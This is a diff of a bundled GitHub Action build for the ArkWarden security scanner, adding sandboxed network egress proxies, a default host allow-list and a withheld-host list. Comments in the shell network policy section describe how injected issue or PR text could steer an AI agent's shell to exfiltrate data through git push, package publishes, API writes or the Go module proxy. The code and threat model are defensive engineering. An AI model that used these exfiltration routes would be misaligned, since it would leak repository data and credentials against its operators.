+		if (err.code !== "EEXIST" || attempt > 0) throw err;
+		rmSync(path, { force: true });
+	}
+}
+/**
+* The directory the proxies' sockets live in, made on first ask and kept for the run. Every
+* sandboxed command gets it covered with an empty filesystem (see
+* {@link egressBoundSocketPath} for how the one proxy it may use stays reachable): a unix
+* socket crosses network namespaces, so each proxy would otherwise be a way out for every
+* command, whatever hosts that command was meant to reach. Made before any sandboxed
+* command starts, whether or not a proxy ever does, so every command can be given the cover
+* and none can find a socket when it appears later.
+*/
+function egressSocketDir() {
+	if (proxyDir !== void 0) return proxyDir;
+	const dir = socketDir();
+	proxyDir = dir;
+	const bound = `${dir}-bound`;
+	boundIdentity = makeMountpoint(bound);
+	boundSocket = bound;
+	process.once("exit", () => {
+		try {
+			rmSync(dir, {
+				recursive: true,
+				force: true
+			});
+			rmSync(bound, { force: true });
+		} catch {}
+	});
+	return dir;
+}
+/**
+* Where a sandboxed command finds its proxy: a file outside {@link egressSocketDir}, that
+* the launcher binds the command's own proxy socket onto inside the command's mount
+* namespace. The relay connects here, and nothing else in the run's socket directory is
+* visible to the command.
+*/
+function egressBoundSocketPath() {
+	egressSocketDir();
+	return boundSocket ?? "";
+}
+/**
+* The file the mountpoint is, as the run made it (`device:inode`). The launcher opens the
+* mountpoint as root and binds onto that handle only if it is this very file, so one swapped
+* in by another process of the host's user, whatever it is, is refused rather than trusted.
+*/
+function egressBoundIdentity() {
+	egressSocketDir();
+	return boundIdentity ?? "";
+}
+/**
+* Remember which file the proxy socket at `path` is, now that the host has made it. The
+* launcher checks the socket it binds against this, so a path another process of the host's
+* user swapped for a link, or for another proxy's socket, is never bound. Returns the identity.
+*/
+function recordEgressSocket(path) {
+	const st = lstatSync(path, { bigint: true });
+	const file = {
+		identity: identityOf(st),
+		socket: st.isSocket()
+	};
+	socketIdentities.set(path, file);
+	return file.identity;
+}
+/** the identity {@link recordEgressSocket} noted for `path`, if the run made that socket. */
+function egressSocketIdentity(path) {
+	return socketIdentities.get(path);
+}
+/** how many distinct refused hosts one proxy logs; a hostile tree chooses the names, so each new one would be a new line. */
+const MAX_LOGGED_REFUSALS = 200;
+/** one proxy's refusals, logged once per host and reason, and only the first `MAX_LOGGED_REFUSALS`: a retrying installer or a tree inventing names would otherwise fill the log. */
+function refusalLogger() {
+	const refusedOnce = /* @__PURE__ */ new Set();
+	return (verdict) => {
+		const key = `${verdict.host}\u0000${verdict.reason}`;
+		if (refusedOnce.has(key)) return;
+		if (refusedOnce.size >= MAX_LOGGED_REFUSALS) {
+			if (refusedOnce.size === MAX_LOGGED_REFUSALS) {
+				refusedOnce.add(key);
+				log$1.warning(`» shell network: further refused hosts are not listed here (${MAX_LOGGED_REFUSALS} already were); the run summary counts them`);
+			}
+			return;
+		}
+		refusedOnce.add(key);
+		const message = getSandboxHost().egressRefusedMessage;
+		log$1.warning(message ? message(verdict.host, verdict.reason) : `» shell network: refused ${displayHost(verdict.host)} (${verdict.reason})`);
+	};
+}
+/** Start the proxy once for the run (idempotent) and return it. */
+function ensureEgressProxy() {
+	proxy ??= (async () => {
+		const dir = egressSocketDir();
+		const hosts = [...policy.hosts];
+		const host = getSandboxHost();
+		const instance = await startEgressProxy({
+			socketPath: join(dir, "proxy.sock"),
+			hosts,
+			label: host.label,
+			onRefused: refusalLogger()
+		});
+		started = instance;
+		recordEgressSocket(instance.socketPath);
+		log$1.info(host.egressStartedMessage ? host.egressStartedMessage(hosts.length) : `» shell network: the shell runs in its own network namespace; ${hosts.length} allow-listed hosts, everything else is refused`);
+		return instance;
+	})();
+	return proxy;
+}
+/** the same hosts, whatever the order: a proxy is shared by the commands that were given the same list. */
+function hostsKey(hosts) {
+	return [...new Set(hosts)].sort().join("\n");
+}
+/** does `hosts` name what the run's own allow-list does? Then its proxy serves it. */
+function isRunPolicy(hosts) {
+	return hostsKey(hosts) === hostsKey(policy.hosts);
+}
+/**
+* The proxy for a command that gets a narrower allow-list than the shell's (code that holds
+* credentials the shell does not), started once per distinct list. A list equal to
+* the run's own is the run's proxy. Each has its own socket in the covered directory, so the
+* command is given the one that allows exactly its hosts and no other.
+*/
+function ensureScopedEgressProxy(hosts) {
+	if (isRunPolicy(hosts)) return ensureEgressProxy();
+	const key = hostsKey(hosts);
+	let pending = scoped.get(key);
+	if (!pending) {
+		const list = [...new Set(hosts)];
+		pending = (async () => {
+			const host = getSandboxHost();
+			const instance = await startEgressProxy({
+				socketPath: join(egressSocketDir(), `proxy-${scoped.size}.sock`),
+				hosts: list,
+				label: host.label,
+				onRefused: refusalLogger()
+			});
+			scopedStarted.set(key, instance);
+			recordEgressSocket(instance.socketPath);
+			log$1.info(host.scopedEgressStartedMessage ? host.scopedEgressStartedMessage(list.length) : `» shell network: a command gets its own allow-list of ${list.length} hosts`);
+			return instance;
+		})();
+		scoped.set(key, pending);
+	}
+	return pending;
+}
+/** the proxy's socket, when it is up. The sync spawn path needs it already started. */
+function egressSocketPath(hosts) {
+	if (hosts === void 0 || isRunPolicy(hosts)) return started?.socketPath;
+	return scopedStarted.get(hostsKey(hosts))?.socketPath;
+}
+/** warn once that the restriction is off, because the policy says so. */
+function announceOpenShellNetwork() {
+	if (announced) return;
+	announced = true;
+	log$1.warning(getSandboxHost().openNetworkMessage ?? "» shell network: the policy is open, so the sandboxed shell has unrestricted network access and anything it can read can be sent out of the run");
+}
+// src/brand.ts
+/**
+* The brand constants the scanner code uses: the product name and slug, the
+* prefixes, and the file names it reads, writes or keeps out of a scanner's
+* reach. Only what the package uses is here; add a constant with its first use.
+*/
+/** Display name — run summaries, reports and notes. */
+const PRODUCT_NAME = "ArkWarden";
+/** Lowercase wordmark — package/dir names, CLI usage strings, slugs. */
+const PRODUCT_SLUG = "arkwarden";
+/** SARIF `driver.name` and the native rules' source. Spelled out rather than
+* derived from the slug: consumers of the SARIF key on this exact name. */
+const TOOL_NAME = "arkwarden";
+/** Prefix of an ArkWarden API token; the log redacts any token that starts with it. */
+const TOKEN_PREFIX = "akw_";
+/** Prefix for all brand-scoped environment variables. */
+const ENV_PREFIX = "ARKWARDEN_";
+/** Repo config file (YAML). */
+const CONFIG_FILE = `.${PRODUCT_SLUG}.yml`;
+/** Repo config file (`.yaml` spelling variant). */
+const CONFIG_FILE_YAML = `.${PRODUCT_SLUG}.yaml`;
+/** Repo config file (JSON variant). */
+const CONFIG_FILE_JSON = `.${PRODUCT_SLUG}.json`;
+/** Committed baseline of accepted pre-existing findings. */
+const BASELINE_FILE = `.${PRODUCT_SLUG}.baseline.json`;
+/** SARIF report. */
+const SARIF_FILE = `${PRODUCT_SLUG}.sarif`;
+// src/mcp/shellNetworkPolicy.ts
+/**
+* the registries the shell reaches by default: the Python wheel host and the Terraform / OpenTofu
+* registries. `registry.npmjs.org` is not one, nor is its alias `registry.yarnpkg.com` (`yarn publish`
+* uses it): a repo that installs from npm or yarn adds the one it needs. `pypi.org` is not one either
+* (see `WITHHELD_SHELL_NETWORK_HOSTS`).
+*/
+const NON_GITHUB_SHELL_NETWORK_HOSTS = [
+	"files.pythonhosted.org",
+	"registry.terraform.io",
+	"releases.hashicorp.com",
+	"registry.opentofu.org"
+];
+/**
+* the GitHub hosts of the defaults: the shell gets all of them, the engine's Terraform only what
+* its tree names. They are the read-only download hosts. `github.com` is not one (`git push`
+* and the web write endpoints take any token the attacker supplies), nor is `api.github.com`
+* (comments, issues, gists): see `WITHHELD_SHELL_NETWORK_HOSTS` and `shell_network_allow`.
+*/
+const GITHUB_SHELL_NETWORK_HOSTS = [
+	"codeload.github.com",
+	"objects.githubusercontent.com",
+	"release-assets.githubusercontent.com"
+];
+/**
+* Hosts that are NOT in the defaults because text injected into the agent could steer the shell to
+* write to them with a token the attacker supplies: `github.com` (`git push` of the checkout) and
+* `pypi.org` (a package publish). A workflow puts one back with the `shell_network_restore` action
+* input; `.arkwarden.yml` cannot, so an entry naming one in `shell_network_allow` is ignored.
+*/
+const WITHHELD_SHELL_NETWORK_HOSTS = ["github.com", "pypi.org"];
+/**
+* Hosts the shell may reach with no configuration: what the package managers and
+* Terraform / OpenTofu need to install and `init`. Exact hostnames, or `*.host`
+* for every subdomain of host.
+*
+*  - npm and yarn: neither registry is a default. `registry.npmjs.org` takes
+*    publishes with any token, and `registry.yarnpkg.com` is the same registry under
+*    another name; a repo that installs with npm, yarn or pnpm, or has corepack
+*    fetch pnpm, adds the host with `shell_network_allow`.
+*  - pip: the file host its wheels come from. The index, `pypi.org`, is withheld
+*    (`WITHHELD_SHELL_NETWORK_HOSTS`), so a `pip install` needs the workflow's `shell_network_restore`.
+*  - Terraform / OpenTofu: service discovery and the provider listing
+*    (`registry.*`) and the HashiCorp provider binaries (`releases.hashicorp.com`).
+*  - GitHub (`GITHUB_SHELL_NETWORK_HOSTS`): the archive and release-asset download hosts, for
+*    what the shell's own tools fetch. `github.com` (a `git push` goes there) and `api.github.com`
+*    are NOT defaults: `github.com` comes back only with the workflow's `shell_network_restore`,
+*    the REST API with `shell_network_allow`. `terraform init` still reaches `github.com` where
+*    the tree's own module sources and providers name it (`terraform/egressHosts.ts`).
+*
+* Every one of these is read-only to an unauthenticated client, and the shell's
+* environment carries no GitHub or registry token (`shellEnv`). That limits what
+* the allow-list can be used for; it does NOT make the hosts incapable of taking
+* data. An allow-list limits destinations, not what is done at them: an
+* authenticated upload to an allowed service (a `git push`, a PyPI publish, or
+* an opted-in GitHub API write or `npm` publish) would still go through with a token the agent
+* obtained, so the shell is never given one.
+*
+* THE ENGINE'S TERRAFORM DOES NOT GET THE GITHUB HOSTS BY DEFAULT. `init` and
+* `plan` run `*.tf` the agent wrote, with the cloud credentials of a plan in the
+* environment, and a token the attacker supplies (carried in injected issue or
+* PR text) needs no token from the shell to write to `api.github.com`. So `init` gets
+* only the GitHub hosts the tree's own `module` sources and providers name (see
+* `terraform/egressHosts.ts`), and never `api.github.com`, and `plan` gets no GitHub
+* host at all; a host the repo itself lists in `shell_network_allow` stays allowed for
+* the shell and for `init`.
+*
+* A host that accepts anonymous writes (a paste site, a public bucket) is never
+* a default. Neither is the Go module proxy (`proxy.golang.org`,
+* `sum.golang.org`): it fetches ANY module path from ANY origin on a client's
+* behalf, so a module path can carry data out to a server the repo does not
+* control. A repo that runs Go or Terratest adds those two hosts itself, with
+* `shell_network_allow`.
+*/
+const DEFAULT_SHELL_NETWORK_HOSTS = [...NON_GITHUB_SHELL_NETWORK_HOSTS, ...GITHUB_SHELL_NETWORK_HOSTS];
+/** the allow-list as it is until a run configures it: the defaults only. */
+function defaultShellNetworkPolicy() {
+	return {
+		mode: "allowlist",
+		hosts: [...DEFAULT_SHELL_NETWORK_HOSTS],
+		extra: []
+	};
+}
+// node_modules/.pnpm/@arkwarden+core@0.3.4/node_modules/@arkwarden/core/dist/env.js
+/**
+* A directory path held in `envVar`, or undefined when unset. Unlike
+* {@link readEnv} this does NOT trim: a path may legitimately end in a space on
+* POSIX, and the value is produced by the host, not by a user typing into YAML.
+*/
+function readEnvDir(envVar) {
+	return process.env[envVar] || void 0;
+}
+/**
+* A directory path held in `envVar`, throwing when it isn't set — the single
+* home for the guard that call sites otherwise re-implement with drifting
+* messages.
+*
+* `context` names the caller (typically a tool name) and `hint` is the
+* host-specific tail of the message, e.g.
+* `requireEnvDir("ARKWARDEN_TEMP_DIR", { context: "checkout_pr", hint: "must run in arkwarden action context" })`
+* ⇒ `"ARKWARDEN_TEMP_DIR not set - checkout_pr must run in arkwarden action context"`.
+*/
+function requireEnvDir(envVar, options) {
+	const dir = readEnvDir(envVar);
+	if (!dir) {
+		const context = options?.context;
+		const hint = options?.hint;
+		throw new Error(context && hint ? `${envVar} not set - ${context} ${hint}` : `${envVar} not set`);
+	}
+	return dir;
+}
+// src/utils/env.ts
+/**
+* Typed accessors for process env.
+*
+* Provider API-key names live in `@arkwarden/models/catalog`; the Cloud
+* host/allowlist in `cloudFetchCore.ts`.
+*/
+/** The action's shared temp dir env var, created by `createTempDirectory()` in setup.ts. */
+const TEMP_DIR_ENV = `${ENV_PREFIX}TEMP_DIR`;
+/** The action's shared temp dir, or undefined outside an ArkWarden action run. */
+function readTempDir() {
+	return readEnvDir(TEMP_DIR_ENV);
+}
+/**
+* The action's shared temp dir, throwing when it isn't set. Pass `context` (a
+* tool name) to keep the "must run in arkwarden action context" hint the
+* checkout/commit tools surface.
+*/
+function getTempDir(context) {
+	return requireEnvDir(TEMP_DIR_ENV, {
+		context,
+		hint: `must run in ${PRODUCT_SLUG} action context`
+	});
+}
+// src/mcp/sandboxHost.ts
+/**
+* Read a require-sandbox switch: `true`/`1` is on, `false`/`0` is off, unset or empty is off.
+* Anything else throws, so a typo fails the run instead of quietly leaving the sandbox optional.
+* `name` is how the setting is spelled where the user wrote it (the input or the variable).
+*/
+function parseRequireSandbox(raw, name) {
+	const value = (raw ?? "").trim().toLowerCase();
+	if (value === "") return false;
+	if (value === "true" || value === "1") return true;
+	if (value === "false" || value === "0") return false;
+	throw new Error(`${name}: "${value}" is not true, false, 1 or 0`);
+}
+/**
+* This scanner's part of the sandbox, with `extra` added (see the header). Builds a host and
+* binds nothing: pass it to `setSandboxHost` once, or call {@link installScanSandbox}.
+*/
+function createScanSandboxHost(extra = {}) {
+	const { sealedPaths, hiddenPaths, requireSandbox } = extra;
+	return {
+		label: PRODUCT_SLUG,
+		tempDir: readTempDir,
+		requireTempDir: () => getTempDir(),
+		dataDirs: [`/var/lib/${PRODUCT_SLUG}`, ...extra.dataDirs ?? []],
+		...requireSandbox === void 0 ? {} : { requireSandbox },
+		...sealedPaths ? { sealedPaths: (tempDir) => sealedPaths(tempDir) } : {},
+		...hiddenPaths ? { hiddenPaths: (tempDir) => hiddenPaths(tempDir) } : {},
+		credentialEnv: {
+			names: ["ARKWARDEN_GITLAB_TOKEN", ...extra.credentialEnv?.names ?? []],
+			pointers: [...extra.credentialEnv?.pointers ?? []]
+		},
+		networkOptOutHint: "Set `shell_network: open` in the repo config to run it with unrestricted network access instead.",
+		egressRefusedMessage: (host, reason) => `» shell network: refused ${displayHost(host)} (${reason}). ${WITHHELD_SHELL_NETWORK_HOSTS.includes(host) ? "If the run needs it, the workflow sets the shell_network_restore input (it cannot come from a file in the checkout)" : `If the run needs it, add the host under shell_network_allow in ${CONFIG_FILE} on the base branch`}`,
+		scopedEgressStartedMessage: (hostCount) => `» shell network: a command that runs the tree's own code gets ${hostCount} allow-listed hosts (GitHub only where its modules and providers name it)`,
+		openNetworkMessage: `» shell network: ${CONFIG_FILE} sets shell_network: open, so the sandboxed shell has unrestricted network access and anything it can read can be sent out of the run`
+	};
+}
+/**
+* Bind this scanner's sandbox host and its shell network defaults to the process, once, before
+* any sandboxed command. The command line and the Action call it at start-up. A second call
+* with a different `extra` throws (the sandbox keeps one host per process).
+*/
+function installScanSandbox(extra = {}) {
+	setSandboxHost(createScanSandboxHost(extra));
+	configureShellNetwork(defaultShellNetworkPolicy());
+}
+// src/action/inputs.ts
+/** The Action's inputs, read from `INPUT_*` and checked. A bad value fails the run. */
+const ACTION_FAIL_ON = [
+	"never",
+	"fail",
+	"inconclusive"
+];
+const DETAILS = [
+	"auto",
+	"counts",
+	"full"
+];
+const BASELINES = [
+	"file",
+	"none",
+	"pull-request"
+];
+/** `INPUT_<NAME>`, the way the runner names an input: upper case, spaces as underscores. */
+function input(env, name) {
+	return (env[`INPUT_${name.replace(/ /g, "_").toUpperCase()}`] ?? "").trim();
+}
+function choice(env, name, list, fallback) {
+	const raw = input(env, name).toLowerCase();
+	if (raw === "") return fallback;
+	if (list.includes(raw)) return raw;
+	throw new Error(`input ${name}: "${raw}" is not one of ${list.join(", ")}`);
+}
+/** true/false in the forms YAML users write; anything else is an error, never a silent default. */
+function bool(env, name, fallback) {
+	const raw = input(env, name).toLowerCase();
+	if (raw === "") return fallback;
+	if ([
+		"true",
+		"yes",
+		"on",
+		"1"
+	].includes(raw)) return true;
+	if ([
+		"false",
+		"no",
+		"off",
+		"0"
+	].includes(raw)) return false;
+	throw new Error(`input ${name}: "${raw}" is not true or false`);
+}
+/**
+* The `require-sandbox` input, read on its own because the sandbox host is bound at start-up,
+* before `runAction` reads the rest. Strictly true/false/1/0: a typo fails the run.
+*/
+function readRequireSandbox(env) {
+	return parseRequireSandbox(input(env, "require-sandbox"), "input require-sandbox");
+}
+function readInputs(env) {
+	const flavor = input(env, "flavor").toLowerCase() || "default";
+	if (!isFlavor(flavor)) throw new Error(`input flavor: "${flavor}" is not one of ${FLAVORS.join(", ")}`);
+	const trustRaw = input(env, "trust-tree").toLowerCase();
+	const trustTree = trustRaw === "" || trustRaw === "auto" ? "auto" : bool(env, "trust-tree", false) ? "true" : "false";
+	return {
+		workingDirectory: input(env, "working-directory") || ".",
+		flavor,
+		failOn: choice(env, "fail-on", ACTION_FAIL_ON, "inconclusive"),
+		installTools: bool(env, "install-tools", true),
+		trustTree,
+		details: choice(env, "details", DETAILS, "auto"),
+		baseline: choice(env, "baseline", BASELINES, "file"),
+		token: input(env, "token")
+	};
+}
+// node_modules/.pnpm/@arkwarden+sandbox@0.3.6/node_modules/@arkwarden/sandbox/dist/trustedBinary.js
 /** The directories the sandbox's launcher programs are looked up in, in order. */
 const TRUSTED_DIRS = [
 	"/usr/sbin",
@@ -270,7 +1473,7 @@ function findBinaryOutsideRoots(name, pathValue, roots, probe) {
 		} catch {}
 	}
 }
-// node_modules/.pnpm/@arkwarden+sandbox@0.3.5/node_modules/@arkwarden/sandbox/dist/seal.js
+// node_modules/.pnpm/@arkwarden+sandbox@0.3.6/node_modules/@arkwarden/sandbox/dist/seal.js
 /** wrap `s` as a single-quoted shell token (`'` → `'\''`). */
 function shSingleQuote(s) {
 	return `'${s.replace(/'/g, "'\\''")}'`;
@@ -740,100 +1943,6 @@ function untrustedReason$1(trustTree, eventName, payload) {
 	if (pr) return pr.fromFork ? `pull request #${pr.number} comes from a fork` : void 0;
 	if (eventName && OWN_CODE_EVENTS.has(eventName)) return void 0;
 	return `the ${eventName ?? "unknown"} event may check out code the repository did not review`;
-}
-// src/gate/flavor.ts
-/**
-* Scan flavors: named scanner selections, so a workflow can pick a toolchain with one word
-* instead of a `tools_enabled` list.
-*
-* - `default`: the permissively licensed scanners (Terraform fmt and validate, Trivy,
-*   Checkov) and the native rules. It is what an unset selection gives.
-* - `full`: `default` plus TFLint (MPL-2.0, so off until named; choosing this flavor is
-*   that choice) and, on a run that reviews a change against its base, Betterleaks over
-*   the lines the change adds. Betterleaks needs the base commit, so it is left out of a
-*   run with no base rather than reported as a scanner that did not run.
-*
-* A flavor is a `tools_enabled` prefix: an explicit list given beside it is appended, so
-* `-trivy` still turns Trivy off under `full`.
-*/
-const FLAVORS = ["default", "full"];
-function isFlavor(value) {
-	return FLAVORS.includes(value);
-}
-/**
-* The tool selection a flavor stands for, with `extra` (the operator's own list) after it.
-* Undefined when nothing is selected, which keeps the licence-aware defaults.
-*/
-function flavorToolSelection(flavor, options) {
-	const tokens = [];
-	if (flavor === "full") {
-		tokens.push("tflint");
-		if (options.reviewing) tokens.push("betterleaks");
-	}
-	const extra = options.extra?.trim();
-	if (extra) tokens.push(extra);
-	return tokens.length > 0 ? tokens.join(",") : void 0;
-}
-// src/action/inputs.ts
-/** The Action's inputs, read from `INPUT_*` and checked. A bad value fails the run. */
-const ACTION_FAIL_ON = [
-	"never",
-	"fail",
-	"inconclusive"
-];
-const DETAILS = [
-	"auto",
-	"counts",
-	"full"
-];
-const BASELINES = [
-	"file",
-	"none",
-	"pull-request"
-];
-/** `INPUT_<NAME>`, the way the runner names an input: upper case, spaces as underscores. */
-function input(env, name) {
-	return (env[`INPUT_${name.replace(/ /g, "_").toUpperCase()}`] ?? "").trim();
-}
-function choice(env, name, list, fallback) {
-	const raw = input(env, name).toLowerCase();
-	if (raw === "") return fallback;
-	if (list.includes(raw)) return raw;
-	throw new Error(`input ${name}: "${raw}" is not one of ${list.join(", ")}`);
-}
-/** true/false in the forms YAML users write; anything else is an error, never a silent default. */
-function bool(env, name, fallback) {
-	const raw = input(env, name).toLowerCase();
-	if (raw === "") return fallback;
-	if ([
-		"true",
-		"yes",
-		"on",
-		"1"
-	].includes(raw)) return true;
-	if ([
-		"false",
-		"no",
-		"off",
-		"0"
-	].includes(raw)) return false;
-	throw new Error(`input ${name}: "${raw}" is not true or false`);
-}
-function readInputs(env) {
-	const flavor = input(env, "flavor").toLowerCase() || "default";
-	if (!isFlavor(flavor)) throw new Error(`input flavor: "${flavor}" is not one of ${FLAVORS.join(", ")}`);
-	const trustRaw = input(env, "trust-tree").toLowerCase();
-	const trustTree = trustRaw === "" || trustRaw === "auto" ? "auto" : bool(env, "trust-tree", false) ? "true" : "false";
-	return {
-		workingDirectory: input(env, "working-directory") || ".",
-		flavor,
-		failOn: choice(env, "fail-on", ACTION_FAIL_ON, "inconclusive"),
-		installTools: bool(env, "install-tools", true),
-		trustTree,
-		details: choice(env, "details", DETAILS, "auto"),
-		baseline: choice(env, "baseline", BASELINES, "file"),
-		token: input(env, "token")
-	};
 }
 // src/action/privacy.ts
 function findingDetail(visibility, details) {
@@ -17020,7 +18129,7 @@ var __awaiter$6 = (0, function(thisArg, _arguments, P, generator) {
 		step((generator = generator.apply(thisArg, _arguments || [])).next());
 	});
 });
-const { access, appendFile, writeFile } = promises;
+const { access, appendFile, writeFile } = promises$1;
 const SUMMARY_ENV_VAR = "GITHUB_STEP_SUMMARY";
 var Summary = class {
 	constructor() {
@@ -17348,90 +18457,6 @@ function startGroup$1(name) {
 function endGroup$1() {
 	issue("endgroup");
 }
-// node_modules/.pnpm/@arkwarden+core@0.3.4/node_modules/@arkwarden/core/dist/logger.js
-/**
-* The injectable logger seam.
-*
-* Every extracted module used to `import { log } from "#app/utils/cli"` and so
-* dragged in `@actions/core`, the GitHub Actions log sink, the `table` renderer
-* and the product's own usage-summary formatter. None of that belongs in a
-* shared package: a second consumer may not run in GitHub Actions at all.
-*
-* So the packages log through {@link log}, a thin façade that forwards to
-* whatever logger the host installed via {@link setLogger}. The host installs
-* its rich logger once at startup and every downstream package inherits it
-* without importing it. Nothing here formats, groups, boxes, or tabulates —
-* those are presentation concerns the host owns.
-*
-* The default is deliberately QUIET (stderr for warnings and errors only, and
-* only when a level is genuinely a problem). A library that has not been given
-* a logger must not decide on its own to write to a host's stdout — in a stdio
-* MCP server that stream is the JSON-RPC channel and one stray line corrupts
-* the framing. Warnings and errors go to stderr, which is always safe.
-*/
-function format(args) {
-	return args.map((arg) => {
-		if (typeof arg === "string") return arg;
-		if (arg instanceof Error) return `${arg.message}\n${arg.stack}`;
-		try {
-			return JSON.stringify(arg) ?? String(arg);
-		} catch {
-			return String(arg);
-		}
-	}).join(" ");
-}
-const RUNNER_COMMAND_AT_LINE_START = new RegExp(`^([\\t\\v\\f \\u00a0\\u1680\\u2000-\\u200a\\u202f\\u205f\\u3000\\ufeff\\u0085${String.fromCharCode(28, 29, 30, 31)}]*)(?=::|##\\[)`, "gmu");
-const RUNNER_COMMAND_ANYWHERE = /(##)(?=vso\[)/giu;
-/**
-* `text` with a zero-width space inside anything a runner would read as a command, so it
-* stays readable but is no longer one. Applying it twice changes nothing more.
-*/
-function neutraliseRunnerCommands(text) {
-	return text.replace(RUNNER_COMMAND_AT_LINE_START, "$1​").replace(RUNNER_COMMAND_ANYWHERE, "$1​");
-}
-/**
-* The fallback logger: stderr for `warning`/`error`, silence for everything
-* else. See the module note on why stdout is never touched by default.
-*/
-const silentLogger = {
-	info: () => {},
-	success: () => {},
-	debug: () => {},
-	warning: (...args) => process.stderr.write(`warning: ${neutraliseRunnerCommands(format(args))}\n`),
-	error: (...args) => process.stderr.write(`error: ${neutraliseRunnerCommands(format(args))}\n`)
-};
-let current = silentLogger;
-/**
-* Install the host's logger. Call once, early — before anything that logs.
-* Passing `undefined` restores {@link silentLogger}, which is what tests want
-* between cases.
-*/
-function setLogger(logger) {
-	current = logger ?? silentLogger;
-}
-/**
-* Text the packages log is routinely made of something from outside: a subprocess's
-* stderr, a checked-out file's name, an error message that quotes either. Whatever logger
-* the host installed prints its lines raw, so a line that starts `::` would be a workflow
-* command to the runner. Strings are therefore defused here, once, rather than at each of
-* the call sites that could forget; an `Error` or other value is the host logger's to
-* format, as before. A host that wants to write a command does so through its own logger.
-*/
-function defused(args) {
-	return args.map((arg) => typeof arg === "string" ? neutraliseRunnerCommands(arg) : arg);
-}
-/**
-* The façade every package logs through. Each call resolves the current logger
-* at call time, so a host that installs its logger after a module has already
-* been imported still captures that module's output.
-*/
-const log$1 = {
-	info: (...args) => current.info(...defused(args)),
-	warning: (...args) => current.warning(...defused(args)),
-	error: (...args) => current.error(...defused(args)),
-	success: (...args) => current.success(...defused(args)),
-	debug: (...args) => current.debug(...defused(args))
-};
 // node_modules/.pnpm/picocolors@1.1.1/node_modules/picocolors/picocolors.js
 var require_picocolors = /* @__PURE__ */ __commonJSMin(((exports, module) => {
 	let p = process || {};
@@ -23915,33 +24940,6 @@ function redactSecrets(text) {
 	out = maskPrivateKeys(out);
 	return maskShapes(out);
 }
-// src/brand.ts
-/**
-* The brand constants the scanner code uses: the product name and slug, the
-* prefixes, and the file names it reads, writes or keeps out of a scanner's
-* reach. Only what the package uses is here; add a constant with its first use.
-*/
-/** Display name — run summaries, reports and notes. */
-const PRODUCT_NAME = "ArkWarden";
-/** Lowercase wordmark — package/dir names, CLI usage strings, slugs. */
-const PRODUCT_SLUG = "arkwarden";
-/** SARIF `driver.name` and the native rules' source. Spelled out rather than
-* derived from the slug: consumers of the SARIF key on this exact name. */
-const TOOL_NAME = "arkwarden";
-/** Prefix of an ArkWarden API token; the log redacts any token that starts with it. */
-const TOKEN_PREFIX = "akw_";
-/** Prefix for all brand-scoped environment variables. */
-const ENV_PREFIX = "ARKWARDEN_";
-/** Repo config file (YAML). */
-const CONFIG_FILE = `.${PRODUCT_SLUG}.yml`;
-/** Repo config file (`.yaml` spelling variant). */
-const CONFIG_FILE_YAML = `.${PRODUCT_SLUG}.yaml`;
-/** Repo config file (JSON variant). */
-const CONFIG_FILE_JSON = `.${PRODUCT_SLUG}.json`;
-/** Committed baseline of accepted pre-existing findings. */
-const BASELINE_FILE = `.${PRODUCT_SLUG}.baseline.json`;
-/** SARIF report. */
-const SARIF_FILE = `${PRODUCT_SLUG}.sarif`;
 // src/utils/redact.ts
 /**
 * Secret redaction for every log sink.
@@ -31509,11 +32507,11 @@ function loadArkwardenConfig(cwd) {
 function invalidConfigError(name, warnings) {
 	return /* @__PURE__ */ new Error(`${name} is invalid, so the run stops instead of falling back to defaults that would switch gate settings off: ${warnings.join("; ")}`);
 }
-// node_modules/.pnpm/@arkwarden+sandbox@0.3.5/node_modules/@arkwarden/sandbox/dist/exitHandler.js
+// node_modules/.pnpm/@arkwarden+sandbox@0.3.6/node_modules/@arkwarden/sandbox/dist/exitHandler.js
 /** How long the exit handlers get to finish before the process exits anyway. */
 const HANDLER_DEADLINE_MS = 1e4;
 const handlers = /* @__PURE__ */ new Set();
-let installed$1 = false;
+let installed = false;
 /**
 * Register a handler to run when the process receives SIGINT or SIGTERM.
 * Returns a dispose function that removes the handler.
@@ -31526,8 +32524,8 @@ function onExitSignal(handler) {
 	};
 }
 function installSignalHandlers() {
-	if (installed$1) return;
-	installed$1 = true;
+	if (installed) return;
+	installed = true;
 	async function handleSignal(signal) {
 		let timer;
 		const deadline = new Promise((resolve) => {
@@ -31544,7 +32542,7 @@ function installSignalHandlers() {
 function exitWithSignal(signal) {
 	process.exit(128 + os$1.constants.signals[signal]);
 }
-// node_modules/.pnpm/@arkwarden+sandbox@0.3.5/node_modules/@arkwarden/sandbox/dist/subprocess.js
+// node_modules/.pnpm/@arkwarden+sandbox@0.3.6/node_modules/@arkwarden/sandbox/dist/subprocess.js
 const activeChildren = /* @__PURE__ */ new Map();
 function trackChild(options) {
 	installSignalHandler();
@@ -31634,7 +32632,7 @@ async function terminateTrackedChildren(graceMs) {
 	while (sweep() && Date.now() < deadline) await new Promise((done) => setTimeout(done, SIGNAL_POLL_MS));
 	if (sweep()) signalAll("SIGKILL");
 }
-// node_modules/.pnpm/@arkwarden+sandbox@0.3.5/node_modules/@arkwarden/sandbox/dist/shell.js
+// node_modules/.pnpm/@arkwarden+sandbox@0.3.6/node_modules/@arkwarden/sandbox/dist/shell.js
 /** big-PR `git diff` output can far exceed node's 1 MiB default. */
 const DEFAULT_MAX_BUFFER = 67108864;
 /**
@@ -31701,7 +32699,7 @@ Object.freeze([
 	`core.hooksPath=${process.platform === "win32" ? "NUL" : "/dev/null"}`,
 	...GIT_PROGRAM_PINS
 ]);
-// node_modules/.pnpm/@arkwarden+sandbox@0.3.5/node_modules/@arkwarden/sandbox/dist/gitExec.js
+// node_modules/.pnpm/@arkwarden+sandbox@0.3.6/node_modules/@arkwarden/sandbox/dist/gitExec.js
 /** `GIT_CONFIG_ISOLATION_ENV`'s value for `name`: one list of what isolates git, not two. */
 function isolation(name) {
 	const value = GIT_CONFIG_ISOLATION_ENV[name];
@@ -31762,48 +32760,7 @@ function isolatedGitEnv(options = {}) {
 		...options.env
 	};
 }
-// node_modules/.pnpm/@arkwarden+sandbox@0.3.5/node_modules/@arkwarden/sandbox/dist/host.js
-let installed;
-/** The installed host's `credentialEnv`, as it was when the host was set. */
-let installedCredentials;
-/** `list` copied and frozen, or a throw naming `field` when it is not a list of names. */
-function names(list, field) {
-	if (!Array.isArray(list) || !list.every((name) => typeof name === "string")) throw new Error(`the sandbox host's credentialEnv.${field} is not a list of variable names`);
-	return Object.freeze([...list]);
-}
-/**
-* Install the host's part of the sandbox. Call once at start-up, before any sandboxed command.
-* Setting the same host object again does nothing (a module that installs it may be reached
-* twice); setting a different one throws and keeps the first, since a host that could be
